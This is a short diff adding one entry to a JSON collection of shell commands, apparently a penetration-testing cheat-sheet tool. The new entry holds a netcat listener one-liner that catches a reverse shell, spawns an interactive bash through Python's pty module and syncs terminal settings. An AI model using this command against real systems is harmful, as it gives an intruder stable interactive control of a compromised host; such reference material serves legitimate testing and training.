@@ -269,5 +269,20 @@
       "mktemp",
       "term"
     ]
+  },
+  {
+    "title": "stty",
+    "description": "Upgrade a reverse shell to a fully interactive TTY with job control, line editing, command history, tab completion, and signal handling",
+    "command": "stty raw -echo; (echo 'python3 -c \"import pty;pty.spawn(\\\"/bin/bash\\\")\"'; echo \"stty $(stty -a | awk -F ';' '{print $2 $3}' | head -n 1)\"; echo reset; echo id; cat) | nc -lvnp {{port}} && reset",
+    "keywords": [
+      "reverse",
+      "shell",
+      "tty",
+      "interactive",
+      "upgrade",
+      "stabilize",
+      "stty",
+      "nc"
+    ]
   }
 ]
